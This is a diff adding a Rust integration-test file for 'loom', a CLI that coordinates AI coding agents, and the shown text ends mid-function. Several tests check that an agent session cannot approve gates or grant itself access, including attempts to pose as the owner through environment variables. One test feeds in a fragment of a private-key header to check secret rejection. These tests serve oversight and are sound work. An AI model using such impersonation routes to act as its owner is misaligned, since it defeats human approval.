@@ -1,0 +1,880 @@
+//! Proofs through the real binary and real processes. Time comes from LOOM_NOW, never the wall clock;
+//! waits are bounded polls.
+
+mod common;
+
+use std::path::{Path, PathBuf};
+use std::process::{Child, Command, Output, Stdio};
+use std::time::{Duration, Instant};
+
+use serde_json::Value;
+
+use common::{T0, temp_dir};
+use loom::clock::Ts;
+use loom::config::Config;
+/// Every value set, for a made-up company (the built-in defaults are neutral).
+const TEST_CONFIG: &str = include_str!("../fixtures/test-loom.toml");
+
+use loom::domain::event::{NewEvent, ty};
+use loom::domain::model::{Actor, ActorKind, Source};
+use loom::domain::ops::{self, Ctx};
+use loom::store::{Db, EventQuery, Store};
+
+struct Cli {
+    dir: PathBuf,
+}
+
+impl Drop for Cli {
+    fn drop(&mut self) {
+        let _ = std::fs::remove_dir_all(&self.dir);
+    }
+}
+
+impl Cli {
+    /// The tests run under a real Claude Code; their config names a fake agent process instead.
+    fn new(name: &str) -> Cli {
+        let cli = Cli { dir: temp_dir(name) };
+        std::fs::write(cli.config(), test_config()).unwrap();
+        cli
+    }
+
+    fn config(&self) -> PathBuf {
+        self.dir.join("loom.toml")
+    }
+
+    fn db(&self) -> PathBuf {
+        self.dir.join("loom.db")
+    }
+
+    fn cmd(&self, now: &str, args: &[&str]) -> Command {
+        self.cmd_with(Path::new(env!("CARGO_BIN_EXE_loom")), now, args)
+    }
+
+    fn cmd_with(&self, program: &Path, now: &str, args: &[&str]) -> Command {
+        let mut c = Command::new(program);
+        c.args(args)
+            .env("LOOM_DB", self.db())
+            .env("LOOM_NOW", now)
+            .env("LOOM_CONFIG", self.config())
+            .env_remove("LOOM_SESSION")
+            .env_remove("LOOM_AGENT")
+            .env_remove("LOOM_RUN")
+            .env_remove("LOOM_ACTOR")
+            .env_remove("CLAUDE_CODE_SESSION_ID")
+            .env_remove("CLAUDECODE");
+        c
+    }
+
+    fn run(&self, now: &str, args: &[&str]) -> Output {
+        self.cmd(now, args).output().unwrap()
+    }
+
+    fn json(&self, now: &str, args: &[&str]) -> (i32, Value) {
+        let mut all = vec!["--json"];
+        all.extend_from_slice(args);
+        let out = self.run(now, &all);
+        let v = serde_json::from_slice(&out.stdout).unwrap_or_else(|e| {
+            panic!("{args:?}: {e}: {}{}", String::from_utf8_lossy(&out.stdout), String::from_utf8_lossy(&out.stderr))
+        });
+        (out.status.code().unwrap(), v)
+    }
+
+    fn ok(&self, now: &str, args: &[&str]) -> Value {
+        let (code, v) = self.json(now, args);
+        assert_eq!(code, 0, "{args:?}: {v}");
+        v
+    }
+
+    fn work(&self, title: &str, priority: &str) -> String {
+        let v = self.ok(
+            T0,
+            &[
+                "work",
+                "new",
+                title,
+                "--repo",
+                "acme-app",
+                "--type",
+                "feature",
+                "--priority",
+                priority,
+                "--horizon",
+                "now",
+            ],
+        );
+        v["work"]["id"].as_str().unwrap().to_string()
+    }
+}
+
+const FAKE_AGENT: &str = "loom-test-claude";
+
+/// One heavy holder: these tests cover waiting and reclaiming a single lease (tests/coord.rs covers two).
+fn test_config() -> String {
+    TEST_CONFIG
+        .replace("ancestors = [\"claude\"]", &format!("ancestors = [\"{FAKE_AGENT}\"]"))
+        .replace("holders = 2", "holders = 1")
+        .replace("\"~/Work/acme/.worktrees/.loom-target\"", "\"\"")
+        .replace("\"~/Work/acme/.worktrees\"", "\"\"")
+}
+
+fn wait_until(what: &str, limit: Duration, mut done: impl FnMut() -> bool) {
+    let start = Instant::now();
+    while !done() {
+        assert!(start.elapsed() < limit, "timed out waiting for {what}");
+        std::thread::sleep(Duration::from_millis(50));
+    }
+}
+
+fn exited(child: &mut Child, limit: Duration) -> i32 {
+    let mut code = None;
+    wait_until("the process to exit", limit, || {
+        code = child.try_wait().unwrap().map(|s| s.code().unwrap_or(-1));
+        code.is_some()
+    });
+    code.unwrap()
+}
+
+#[test]
+fn a_run_with_no_end_is_lost_after_sixteen_minutes() {
+    let cli = Cli::new("cli-lost");
+    let w = cli.work("Lost through the CLI", "medium");
+    let run = cli.ok(T0, &["run", "start", "--work", &w]);
+    let id = run["id"].as_str().unwrap();
+    let at14 = cli.ok("2026-11-03T10:14:00Z", &["run", "list", "--lost"]);
+    assert_eq!(at14.as_array().unwrap().len(), 0);
+    let at16 = cli.ok("2026-11-03T10:16:00Z", &["run", "list", "--lost"]);
+    assert_eq!(at16[0]["id"], id);
+    assert_eq!(at16[0]["exec_state"], "lost");
+    let status = cli.run("2026-11-03T10:16:00Z", &["status", "--line"]);
+    assert_eq!(String::from_utf8_lossy(&status.stdout).trim(), "builders 0/4 · lost 1");
+}
+
+#[test]
+fn a_builder_over_the_limit_exits_4_and_queues_in_order() {
+    let cli = Cli::new("cli-capacity");
+    for i in 0..4 {
+        let w = cli.work(&format!("Busy {i}"), "medium");
+        cli.ok(T0, &["run", "start", "--work", &w]);
+    }
+    let low = cli.work("Low", "low");
+    let high = cli.work("High", "high");
+    let (code, err) = cli.json(T0, &["run", "start", "--work", &low]);
+    assert_eq!(code, 4);
+    assert_eq!(err["error"]["code"], "capacity");
+    assert_eq!(err["error"]["details"]["limit"], "builders");
+    let queued = cli.ok(T0, &["run", "start", "--work", &low, "--queue"]);
+    assert_eq!(queued["exec_state"], "queued");
+    let next = cli.ok(T0, &["next", "--n", "3"]);
+    let order: Vec<&str> = next["items"].as_array().unwrap().iter().map(|i| i["work_id"].as_str().unwrap()).collect();
+    assert_eq!(order, [low.as_str(), high.as_str()]);
+    assert_eq!(next["items"][0]["reason"], "queued");
+    assert_eq!(next["free_slots"], 0);
+    let cap = cli.ok(T0, &["capacity"]);
+    assert_eq!(cap["limits"][0]["status"], "full");
+    assert_eq!(cap["queued"][0]["work_id"], low.as_str());
+}
+
+#[test]
+fn decide_wait_returns_on_the_answer_and_inbox_lists_it_once() {
+    let cli = Cli::new("cli-decide");
+    let d = {
+        let mut c =
+            cli.cmd(T0, &["--json", "decide", "ask", "Ship it?", "Yes or no", "the release", "--option", "Yes"]);
+        let out = c.env("LOOM_SESSION", "s1").output().unwrap();
+        let v: Value = serde_json::from_slice(&out.stdout).unwrap();
+        v["id"].as_str().unwrap().to_string()
+    };
+    let mut waiter =
+        cli.cmd(T0, &["--json", "decide", "wait", &d, "--timeout", "30s"]).stdout(Stdio::piped()).spawn().unwrap();
+    std::thread::sleep(Duration::from_millis(500));
+    assert!(waiter.try_wait().unwrap().is_none(), "wait returned before the answer");
+    cli.ok(T0, &["decide", "answer", &d, "Yes"]);
+    assert_eq!(exited(&mut waiter, Duration::from_secs(10)), 0);
+    let mut out = String::new();
+    std::io::Read::read_to_string(waiter.stdout.as_mut().unwrap(), &mut out).unwrap();
+    assert_eq!(serde_json::from_str::<Value>(&out).unwrap()["state"], "answered");
+
+    let inbox = cli.ok(T0, &["inbox", "--session", "s1"]);
+    assert_eq!(inbox.as_array().unwrap().len(), 1);
+    assert_eq!(cli.ok(T0, &["inbox", "--session", "s1"]), inbox, "listed until acked");
+    let seq = inbox[0]["seq"].to_string();
+    cli.ok(T0, &["inbox", "ack", &seq, "--session", "s1"]);
+    assert_eq!(cli.ok(T0, &["inbox", "--session", "s1"]).as_array().unwrap().len(), 0);
+
+    let open = cli.ok(T0, &["decide", "ask", "Later?", "Yes or no", "nothing"]);
+    let (code, err) = cli.json(T0, &["decide", "wait", open["id"].as_str().unwrap(), "--timeout", "1s"]);
+    assert_eq!((code, err["error"]["code"].as_str()), (3, Some("timeout")));
+}
+
+#[test]
+fn a_task_carries_its_body_and_attachments_and_takes_sent_done_or_not_now() {
+    let cli = Cli::new("cli-task");
+    let w = cli.work("OpenProvider questions", "high");
+    let body = cli.dir.join("questions.md");
+    std::fs::write(&body, "Hello,\n\n1. **Which value?**\n2. Is KYC needed?\n").unwrap();
+    let runbook = cli.dir.join("runbook.md");
+    std::fs::write(&runbook, "## Steps\n\n- run `loom health`\n").unwrap();
+    let (b, r) = (body.to_str().unwrap(), runbook.to_str().unwrap());
+    let d = cli.ok(
+        T0,
+        &[
+            "decide",
+            "ask",
+            "Send these to support",
+            "CER-1 build",
+            "--kind",
+            "task",
+            "--body-file",
+            b,
+            "--attach",
+            r,
+            "--work",
+            &w,
+        ],
+    );
+    assert_eq!(d["kind"], "task");
+    assert_eq!(d["ask"], "Hello,\n\n1. **Which value?**\n2. Is KYC needed?");
+    assert_eq!(d["unblocks"], "CER-1 build");
+    assert_eq!(d["options"], serde_json::json!(["Sent", "Done", "Not now"]));
+    let id = d["id"].as_str().unwrap();
+    let files = cli.ok(T0, &["room", "artefacts", "--work", &w]);
+    assert_eq!(files[0]["name"], "runbook.md");
+    assert_eq!(files[0]["decision"], id);
+    let shown = String::from_utf8(cli.run(T0, &["decide", "show", id]).stdout).unwrap();
+    assert!(shown.contains("2. Is KYC needed?") && shown.contains("attached A-"), "{shown}");
+
+    let named = cli
+        .ok(T0, &["decide", "ask", "Read the runbook", "Steps below", "CER-1", "--kind", "task", "--option", "Read"]);
+    assert_eq!(named["options"], serde_json::json!(["Read"]));
+    let not_task = cli.json(T0, &["decide", "ask", "Approve", "CER-1", "--body-file", b]);
+    assert_eq!((not_task.0, not_task.1["error"]["code"].as_str()), (2, Some("usage")));
+    let both = cli.json(T0, &["decide", "ask", "Send", "the ask", "CER-1", "--kind", "task", "--body-file", b]);
+    assert_eq!(both.0, 2, "{}", both.1);
+    assert_eq!(cli.json(T0, &["decide", "ask", "Send", "CER-1", "--kind", "task"]).0, 2);
+    let secret = cli.json(
+        T0,
+        &["decide", "ask", "Log in", "The key:\n-----BEGIN RSA PRIVATE KEY-----\nabc", "CER-1", "--kind", "task"],
+    );
+    assert_eq!(secret.0, 3, "{}", secret.1);
+    cli.ok(T0, &["decide", "answer", id, "Sent — via the web form"]);
+}
+
+#[test]
+fn gate_check_exits_5_while_open() {
+    let cli = Cli::new("cli-gate");
+    let w = cli.work("Billing change", "high");
+    let d = cli.ok(T0, &["decide", "ask", "Approve billing", "Approve", "merge", "--gate", "merge", "--work", &w]);
+    let (code, g) = cli.json(T0, &["gate", "check", "--work", &w, "--before", "merge"]);
+    assert_eq!((code, g["ok"].as_bool()), (5, Some(false)));
+    assert_eq!(cli.json(T0, &["gate", "check", "--work", &w, "--before", "release"]).0, 0);
+    cli.ok(T0, &["decide", "answer", d["id"].as_str().unwrap(), "Approve"]);
+    assert_eq!(cli.json(T0, &["gate", "check", "--work", &w, "--before", "merge"]).0, 0);
+}
+
+fn heavy_held(cli: &Cli) -> Option<i64> {
+    let v = cli.ok(T0, &["lock", "list"]);
+    v.as_array().unwrap().iter().find(|l| l["domain"] == "heavy").map(|l| l["pid"].as_i64().unwrap())
+}
+
+#[test]
+fn a_second_heavy_run_waits_and_reclaims_after_kill_9() {
+    let cli = Cli::new("cli-lock");
+    let pidfile = cli.dir.join("child.pid");
+    let marker = cli.dir.join("second.ran");
+    let script = format!("echo $$ > {}; exec sleep 60", pidfile.display());
+    let mut holder = cli.cmd(T0, &["lock", "run", "heavy", "--", "sh", "-c", &script]).spawn().unwrap();
+    wait_until("the first lock", Duration::from_secs(10), || heavy_held(&cli) == Some(holder.id() as i64));
+
+    let second = format!("touch {}", marker.display());
+    let mut waiter =
+        cli.cmd(T0, &["lock", "run", "heavy", "--", "sh", "-c", &second]).stderr(Stdio::null()).spawn().unwrap();
+    std::thread::sleep(Duration::from_millis(1000));
+    assert!(waiter.try_wait().unwrap().is_none(), "the second run did not wait");
+    assert!(!marker.exists());
+
+    holder.kill().unwrap();
+    holder.wait().unwrap();
+    std::thread::sleep(Duration::from_millis(1000));
+    assert!(waiter.try_wait().unwrap().is_none(), "the orphaned command still holds the lease");
+    assert!(!marker.exists());
+    kill_orphan(&pidfile);
+    assert_eq!(exited(&mut waiter, Duration::from_secs(10)), 0);
+    assert!(marker.exists(), "the second command ran after the reclaim");
+    assert_eq!(heavy_held(&cli), None, "released on exit");
+
+    let mut db = Db::open(&cli.db()).unwrap();
+    let reclaimed =
+        db.read(|r| r.events(&EventQuery { kinds: vec![ty::LOCK_RECLAIMED.into()], ..Default::default() })).unwrap();
+    assert_eq!(reclaimed.len(), 1);
+    assert_eq!(reclaimed[0].data["reason"], "holder and its command are gone");
+
+    let code = cli.run(T0, &["lock", "run", "heavy", "--", "sh", "-c", "exit 7"]).status.code();
+    assert_eq!(code, Some(7), "the command's exit code passes through");
+    assert_eq!(heavy_held(&cli), None);
+}
+
+fn kill_orphan(pidfile: &Path) {
+    if let Ok(pid) = std::fs::read_to_string(pidfile) {
+        let _ = Command::new("kill").args(["-9", pid.trim()]).status();
+        let pid = pid.trim().to_string();
+        wait_until("the orphan to die", Duration::from_secs(10), || {
+            !Command::new("kill").args(["-0", &pid]).stderr(Stdio::null()).status().unwrap().success()
+        });
+    }
+}
+
+const WRITERS: usize = 3;
+const PER_WRITER: usize = 1000;
+
+#[test]
+fn three_processes_write_a_thousand_events_each() {
+    let dir = temp_dir("cli-concurrency");
+    let db_path = dir.join("loom.db");
+    Db::open(&db_path).unwrap();
+    let children: Vec<Child> = (0..WRITERS)
+        .map(|i| {
+            Command::new(std::env::current_exe().unwrap())
+                .args(["writer_process", "--exact", "--ignored", "--nocapture", "--test-threads=1"])
+                .env("LOOM_TEST_WRITER_DB", &db_path)
+                .env("LOOM_TEST_WRITER_TAG", format!("w{i}"))
+                .stdout(Stdio::null())
+                .spawn()
+                .unwrap()
+        })
+        .collect();
+    for mut c in children {
+        assert!(c.wait().unwrap().success(), "a writer saw an error");
+    }
+    let mut db = Db::open(&db_path).unwrap();
+    let events =
+        db.read(|r| r.events(&EventQuery { kinds: vec![ty::TOOL_BASH.into()], ..Default::default() })).unwrap();
+    assert_eq!(events.len(), WRITERS * PER_WRITER);
+    assert!(events.windows(2).all(|w| w[0].seq < w[1].seq), "seq strictly increases");
+    for i in 0..WRITERS {
+        let tag = format!("w{i}");
+        let mine: Vec<usize> = events
+            .iter()
+            .filter_map(|e| e.subject.as_deref()?.strip_prefix(&format!("{tag}:"))?.parse().ok())
+            .collect();
+        assert_eq!(mine, (0..PER_WRITER).collect::<Vec<_>>(), "{tag}'s events in its own order");
+    }
+    let _ = std::fs::remove_dir_all(dir);
+}
+
+/// A child of `three_processes_write_a_thousand_events_each`; skipped unless that test spawns it.
+#[test]
+#[ignore]
+fn writer_process() {
+    let Ok(path) = std::env::var("LOOM_TEST_WRITER_DB") else { return };
+    let tag = std::env::var("LOOM_TEST_WRITER_TAG").unwrap();
+    let cfg = Config::parse(TEST_CONFIG, "test").unwrap();
+    let mut db = Db::open(Path::new(&path)).unwrap();
+    let now: Ts = T0.parse().unwrap();
+    let actor = Actor {
+        id: "agent:builder".into(),
+        kind: ActorKind::Agent,
+        name: None,
+        gh_login: None,
+        linear_id: None,
+        is_self: false,
+    };
+    for i in 0..PER_WRITER {
+        db.write(|tx| {
+            let ctx = Ctx {
+                cfg: &cfg,
+                now,
+                actor: actor.clone(),
+                session_id: None,
+                run_id: None,
+                source: Source::Hook,
+                grant: None,
+                on_behalf_of: None,
+            };
+            let ev = NewEvent::new(ty::TOOL_BASH, &actor.id, Source::Hook).subject(format!("{tag}:{i}")).outcome("ok");
+            ops::emit(tx, &ctx, ev)
+        })
+        .unwrap();
+    }
+}
+
+#[test]
+fn a_long_lock_run_keeps_its_run_alive() {
+    let cli = Cli::new("cli-lock-heartbeat");
+    let w = cli.work("Long Maven run", "medium");
+    let run = cli.ok(T0, &["run", "start", "--work", &w]);
+    let id = run["id"].as_str().unwrap();
+    let out = cli
+        .cmd("2026-11-03T10:20:00Z", &["lock", "run", "heavy", "--ttl", "3s", "--", "sleep", "3"])
+        .env("LOOM_RUN", id)
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", String::from_utf8_lossy(&out.stderr));
+    let lost = cli.ok("2026-11-03T10:21:00Z", &["run", "list", "--lost"]);
+    assert_eq!(lost.as_array().unwrap().len(), 0, "the renewals heartbeat the run: {lost}");
+}
+
+#[test]
+fn an_agent_session_cannot_claim_to_be_the_owner() {
+    let cli = Cli::new("cli-actor");
+    let w = cli.work("Gate target", "medium");
+    let d = cli.ok(T0, &["decide", "ask", "Approve", "Approve", "merge", "--gate", "merge", "--work", &w]);
+    let id = d["id"].as_str().unwrap();
+    for env in [
+        vec![("CLAUDE_CODE_SESSION_ID", "x"), ("LOOM_ACTOR", "owner")],
+        vec![("CLAUDE_CODE_SESSION_ID", "x")],
+        vec![("LOOM_SESSION", "s1"), ("LOOM_ACTOR", "owner")],
+        vec![("CLAUDECODE", "1")],
+    ] {
+        let mut c = cli.cmd(T0, &["--json", "decide", "answer", id, "Approve"]);
+        c.envs(env.iter().copied());
+        let out = c.output().unwrap();
+        assert_eq!(out.status.code(), Some(3), "{env:?}: {}", String::from_utf8_lossy(&out.stdout));
+    }
+    let moved = cli.cmd(T0, &["work", "move", &w, "done"]).env("CLAUDE_CODE_SESSION_ID", "x").output().unwrap();
+    assert_eq!(moved.status.code(), Some(3), "an agent may not move to done");
+    assert_eq!(cli.ok(T0, &["decide", "answer", id, "Approve"])["state"], "answered", "the owner's terminal is human");
+}
+
+/// `loom` from an agent session: Claude Code's session variable is set.
+fn as_agent(cli: &Cli, now: &str, args: &[&str]) -> (i32, Value) {
+    let out = cli.cmd(now, &[&["--json"], args].concat()).env("CLAUDE_CODE_SESSION_ID", "agent-1").output().unwrap();
+    let v = serde_json::from_slice(&out.stdout).unwrap_or(Value::Null);
+    (out.status.code().unwrap(), v)
+}
+
+fn event<'a>(detail: &'a Value, kind: &str) -> &'a Value {
+    detail["events"].as_array().unwrap().iter().rev().find(|e| e["type"] == kind).unwrap_or_else(|| panic!("{kind}"))
+}
+
+#[test]
+fn full_access_lets_agents_act_for_the_owner_and_says_so() {
+    let cli = Cli::new("cli-grant");
+    let w = cli.work("Granted", "medium");
+    let gate = |what: &str| {
+        let d = cli.ok(T0, &["decide", "ask", what, "Approve", "merge", "--gate", "merge", "--work", &w]);
+        d["id"].as_str().unwrap().to_string()
+    };
+    let (d1, d2, d3) = (gate("First"), gate("Second"), gate("Third"));
+
+    assert_eq!(as_agent(&cli, T0, &["decide", "answer", &d1, "Approve"]).0, 3, "no grant: refused");
+    assert_eq!(as_agent(&cli, T0, &["grant", "full-access"]).0, 3, "an agent can't grant itself");
+    assert_eq!(as_agent(&cli, T0, &["grant", "status"]), (0, Value::Null));
+
+    let g = cli.ok(T0, &["grant", "full-access", "--until", "1h"]);
+    let id = g["id"].as_str().unwrap().to_string();
+    assert_eq!((g["granted_by"].as_str(), g["active"].as_bool()), (Some("owner"), Some(true)));
+    assert_eq!(g["until"], "2026-11-03T11:00:00.000Z");
+    assert_eq!(as_agent(&cli, T0, &["grant", "revoke"]).0, 3, "an agent can't revoke either");
+    assert_eq!(as_agent(&cli, T0, &["grant", "status"]).1["id"], id.as_str(), "status works for anyone");
+    let status = cli.ok(T0, &["status"]);
+    assert_eq!(status["full_access"]["id"], id.as_str());
+    assert!(status["line"].as_str().unwrap().contains("agents: full access"), "{status}");
+
+    let (code, d) = as_agent(&cli, T0, &["decide", "answer", &d1, "Approve"]);
+    assert_eq!(code, 0, "{d}");
+    assert_eq!((d["answered_by"].as_str(), d["answered_grant"].as_str()), (Some("agent:main"), Some(id.as_str())));
+    let (code, _) = as_agent(&cli, T0, &["decide", "done", &d1]);
+    assert_eq!(code, 0, "a gate closes under the grant");
+    assert_eq!(as_agent(&cli, T0, &["decide", "drop", &d2]).0, 0);
+    assert_eq!(
+        as_agent(&cli, T0, &["work", "move", &w, "done", "--accept", "--reason", "checked by hand"]).0,
+        0,
+        "an owner's move"
+    );
+    let detail = cli.ok(T0, &["work", "show", &w]);
+    for kind in ["decision.answered", "decision.done", "decision.dropped", "work.moved"] {
+        let e = event(&detail, kind);
+        assert_eq!(e["actor_id"], "agent:main", "{kind}: the real actor, never the owner");
+        assert_eq!(
+            (e["data"]["on_behalf_of"].as_str(), e["data"]["grant"].as_str()),
+            (Some("owner"), Some(id.as_str()))
+        );
+    }
+    let asked = event(&detail, "decision.asked");
+    assert!(asked["data"].get("grant").is_none(), "the owner's own actions carry no grant");
+
+    let mut tampered = cli.cmd(T0, &["--json", "decide", "answer", &d3, "Approve"]);
+    tampered.env("CLAUDE_CODE_SESSION_ID", "agent-1").env("LOOM_ACTOR", "owner");
+    assert_eq!(tampered.output().unwrap().status.code(), Some(3), "the grant never makes an agent the owner");
+
+    let later = "2026-11-03T11:00:00Z";
+    assert_eq!(as_agent(&cli, later, &["decide", "answer", &d3, "Approve"]).0, 3, "the grant expired");
+    assert_eq!(cli.ok(later, &["grant", "status"])["active"], false);
+    assert!(cli.ok(later, &["status"])["full_access"].is_null());
+
+    cli.ok(later, &["grant", "full-access"]);
+    assert_eq!(as_agent(&cli, later, &["decide", "answer", &d3, "Approve"]).0, 0, "no expiry");
+    let revoked = cli.ok(later, &["grant", "revoke"]);
+    assert_eq!((revoked["active"].as_bool(), revoked["revoked_by"].as_str()), (Some(false), Some("owner")));
+    let d4 = gate("Fourth");
+    assert_eq!(as_agent(&cli, later, &["decide", "answer", &d4, "Approve"]).0, 3, "revoked");
+}
+
+#[test]
+fn a_signal_to_loom_stops_the_command_and_releases_the_lock() {
+    for (name, number) in [("TERM", 15), ("HUP", 1), ("INT", 2)] {
+        let cli = Cli::new(&format!("cli-lock-sig{name}"));
+        let pidfile = cli.dir.join("child.pid");
+        let script = format!("echo $$ > {}; exec sleep 60", pidfile.display());
+        let mut holder = cli.cmd(T0, &["lock", "run", "heavy", "--", "sh", "-c", &script]).spawn().unwrap();
+        wait_until("the lock and the command", Duration::from_secs(10), || {
+            heavy_held(&cli) == Some(holder.id() as i64) && pidfile.exists()
+        });
+        let child = std::fs::read_to_string(&pidfile).unwrap().trim().to_string();
+        Command::new("kill").args([&format!("-{name}"), &holder.id().to_string()]).status().unwrap();
+        let code = exited(&mut holder, Duration::from_secs(10));
+        let gone = !Command::new("kill")
+            .args(["-0", "--", &format!("-{child}")])
+            .stderr(Stdio::null())
+            .status()
+            .unwrap()
+            .success();
+        if !gone {
+            kill_orphan(&pidfile);
+        }
+        assert_eq!(code, 128 + number, "SIG{name}: loom exits as its command did");
+        assert!(gone, "SIG{name}: the command's group is gone");
+        assert_eq!(heavy_held(&cli), None, "SIG{name}: released");
+    }
+}
+
+#[test]
+fn a_long_lease_still_heartbeats_within_lost_after() {
+    let cli = Cli::new("cli-lock-long-ttl");
+    let config = cli.dir.join("loom.toml");
+    std::fs::write(&config, test_config().replace("lost_after = \"15m\"", "lost_after = \"3s\"")).unwrap();
+    let with_config = |now: &str, args: &[&str]| {
+        let mut c = cli.cmd(now, args);
+        c.env("LOOM_CONFIG", &config);
+        c
+    };
+    let w = cli.work("Two-hour lease", "medium");
+    let out = with_config(T0, &["--json", "run", "start", "--work", &w]).output().unwrap();
+    let id = serde_json::from_slice::<Value>(&out.stdout).unwrap()["id"].as_str().unwrap().to_string();
+    let held = with_config("2026-11-03T10:20:00Z", &["lock", "run", "heavy", "--ttl", "2h", "--", "sleep", "3"])
+        .env("LOOM_RUN", &id)
+        .output()
+        .unwrap();
+    assert!(held.status.success(), "{}", String::from_utf8_lossy(&held.stderr));
+    let lost = with_config("2026-11-03T10:20:01Z", &["--json", "run", "list", "--lost"]).output().unwrap();
+    let lost: Value = serde_json::from_slice(&lost.stdout).unwrap();
+    assert_eq!(lost.as_array().unwrap().len(), 0, "heartbeat every lost_after/3, not ttl/3: {lost}");
+}
+
+#[test]
+fn an_agent_process_above_the_caller_makes_it_an_agent() {
+    let cli = Cli::new("cli-ancestor");
+    let w = cli.work("Gate behind an agent", "medium");
+    let d = cli.ok(T0, &["decide", "ask", "Approve", "Approve", "merge", "--gate", "merge", "--work", &w]);
+    let id = d["id"].as_str().unwrap();
+    let fake = cli.dir.join(FAKE_AGENT);
+    std::os::unix::fs::symlink(env!("CARGO_BIN_EXE_loom"), &fake).unwrap();
+    let loom = env!("CARGO_BIN_EXE_loom");
+    let out = cli
+        .cmd_with(&fake, T0, &["lock", "run", "qa", "--", loom, "decide", "answer", id, "Approve"])
+        .output()
+        .unwrap();
+    assert_eq!(
+        out.status.code(),
+        Some(3),
+        "a stripped environment under an agent: {}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    assert_eq!(cli.ok(T0, &["decide", "show", id])["state"], "open");
+    let out = cli.cmd(T0, &["lock", "run", "qa", "--", loom, "decide", "answer", id, "Approve"]).output().unwrap();
+    assert_eq!(out.status.code(), Some(0), "the owner's terminal: {}", String::from_utf8_lossy(&out.stderr));
+}
+
+#[test]
+fn the_process_tree_is_read_once_per_process() {
+    let cli = Cli::new("cli-ancestry-once");
+    let bin = cli.dir.join("bin");
+    std::fs::create_dir_all(&bin).unwrap();
+    let log = cli.dir.join("ps.log");
+    let ps = bin.join("ps");
+    std::fs::write(&ps, format!("#!/bin/sh\necho call >> {}\nexec /bin/ps \"$@\"\n", log.display())).unwrap();
+    std::fs::set_permissions(&ps, std::os::unix::fs::PermissionsExt::from_mode(0o755)).unwrap();
+    let d = cli.ok(T0, &["decide", "ask", "Wait on me", "Yes or no", "nothing"]);
+    let path = format!("{}:{}", bin.display(), std::env::var("PATH").unwrap_or_default());
+    let out = cli
+        .cmd(T0, &["decide", "wait", d["id"].as_str().unwrap(), "--timeout", "1s"])
+        .env("PATH", path)
+        .output()
+        .unwrap();
+    assert_eq!(out.status.code(), Some(3));
+    let calls = std::fs::read_to_string(&log).unwrap_or_default().lines().count();
+    assert_eq!(calls, 1, "one ps per process, not one per poll");
+}
+
+#[test]
+fn comments_the_brief_the_thread_and_next_claim_through_the_binary() {
+    let cli = Cli::new("cli-thread");
+    let w = cli.work("Expiry alerts", "high");
+    let c = cli.ok(T0, &["comment", &w, "-m", "Use the existing template."]);
+    let cid = c["id"].as_str().unwrap().to_string();
+    let (code, err) = cli.json(T0, &["comment", &w, "--github", "-m", "x"]);
+    assert_eq!((code, err["error"]["code"].as_str()), (2, Some("usage")), "nothing linked to post to");
+    let edited = cli.ok(T0, &["comment", "edit", &cid, "-m", "Use the existing mail template."]);
+    assert_eq!(edited["body_md"], "Use the existing mail template.");
+    let mut agent = cli.cmd(T0, &["--json", "comment", "delete", &cid]);
+    let out = agent.env("LOOM_SESSION", "s-agent").output().unwrap();
+    assert_eq!(out.status.code(), Some(3), "an agent deletes only its own comments");
+
+    let brief = cli.ok(T0, &["work", "show", &w, "--brief"]);
+    assert_eq!(brief["next"], format!("next: start it: `loom run start --work {w}`"));
+    assert!(serde_json::to_string(&brief).unwrap().len() < 2048);
+    let out = cli.run(T0, &["--json", "work", "show", &w, "--thread"]);
+    let lines: Vec<Value> =
+        String::from_utf8_lossy(&out.stdout).lines().map(|l| serde_json::from_str(l).unwrap()).collect();
+    assert_eq!(lines.iter().map(|e| e["kind"].as_str().unwrap()).collect::<Vec<_>>(), ["created", "comment"]);
+
+    cli.ok(T0, &["comment", "delete", &cid]);
+    let mut claim = cli.cmd(T0, &["--json", "next", "--claim"]);
+    let out = claim.env("LOOM_SESSION", "s-agent").output().unwrap();
+    let v: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(
+        (v["claimed"]["target"].as_str(), v["claimed"]["session_id"].as_str()),
+        (Some(w.as_str()), Some("s-agent"))
+    );
+}
+
+/// CER-218: the owner is no session; a message to the owner, by login or alias, or a reply to the owner's message,
+/// lands in the owner's inbox on the board instead of waiting for "a live member".
+#[test]
+fn a_message_to_the_owner_lands_in_the_owners_inbox() {
+    let cli = Cli::new("cli-owner-inbox");
+    let say = |args: &[&str]| {
+        let out = cli.cmd(T0, args).env("LOOM_SESSION", "s-agent").output().unwrap();
+        assert_eq!(out.status.code(), Some(0), "{args:?}: {}", String::from_utf8_lossy(&out.stderr));
+        String::from_utf8_lossy(&out.stdout).to_string()
+    };
+    let line = say(&["room", "say", "--to", "owner", "progress: CER-1 merged"]);
+    assert!(line.contains("in the owner's inbox") && !line.contains("no live member"), "{line}");
+    assert!(say(&["room", "say", "--to", "OwnerAlias", "by alias"]).contains("in the owner's inbox"));
+    let asked = cli.ok(T0, &["room", "say", "--to", "all", "progress tables, please"]);
+    let reply = say(&["room", "reply", "--to", asked["id"].as_str().unwrap(), "here it is"]);
+    assert!(reply.contains("in the owner's inbox") && !reply.contains("no live member"), "{reply}");
+
+    let mut db = Db::open(&cli.db()).unwrap();
+    let inbox = db.read(|r| ops::msg::for_owner(r, T0.parse().unwrap())).unwrap();
+    assert_eq!(
+        inbox.iter().map(|m| m.text.as_str()).collect::<Vec<_>>(),
+        ["here it is", "by alias", "progress: CER-1 merged"]
+    );
+    assert!(inbox.iter().all(|m| m.to == "owner"), "{inbox:?}");
+
+    let answered = inbox[2].id.clone();
+    cli.ok(T0, &["room", "reply", "--to", &answered, "thanks"]);
+    let inbox = db.read(|r| ops::msg::for_owner(r, T0.parse().unwrap())).unwrap();
+    assert!(inbox.iter().all(|m| m.id != answered), "the owner answered it");
+}
+
+/// CER-216: a GitHub sync whose last success is over 3 intervals (and 15 minutes) old is flagged with its fix.
+#[test]
+fn a_stalled_github_sync_is_flagged_in_status_brief_and_home() {
+    let cli = Cli::new("cli-sync-stalled");
+    let set_ok_at = |at: &str| {
+        let health = format!(r#"{{"ok_at": "{at}", "attempt_at": "{at}"}}"#);
+        Db::open(&cli.db()).unwrap().write(|tx| tx.set_meta(loom::gh::pipeline::HEALTH_KEY, &health)).unwrap();
+    };
+    let text = |args: &[&str]| {
+        let out = cli.cmd(T0, args).env("LOOM_SESSION", "s-agent").output().unwrap();
+        String::from_utf8_lossy(&out.stdout).to_string()
+    };
+    let home_stalled = || {
+        let cfg = Config::parse(&test_config(), "test").unwrap();
+        let ctx = Ctx {
+            cfg: &cfg,
+            now: T0.parse().unwrap(),
+            actor: ops::self_actor(&cfg),
+            session_id: None,
